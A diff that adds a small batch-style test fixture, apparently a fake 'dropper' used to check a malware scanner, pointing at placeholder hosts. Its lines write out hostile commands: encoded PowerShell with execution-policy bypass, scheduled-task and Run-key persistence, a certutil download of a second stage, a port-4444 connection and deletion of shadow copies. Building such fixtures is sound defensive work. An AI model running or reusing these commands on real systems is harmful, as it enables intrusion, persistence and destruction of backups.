@@ -1,0 +1,9 @@
+REM Fake "dropper" written for testing the scanner. It is plain text and does nothing.
+REM None of these addresses are real malware infrastructure.
+set URL=http://update-check.example.com/payload.exe
+powershell -NoProfile -ExecutionPolicy Bypass -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIA==
+cmd.exe /c schtasks /create /tn "Updater" /tr C:\Users\Public\payload.exe /sc onlogon
+reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v Updater /d C:\Users\Public\payload.exe
+certutil -urlcache -split -f http://198.51.100.23/stage2.bin
+connect 203.0.113.45:4444
+vssadmin delete shadows /all /quiet
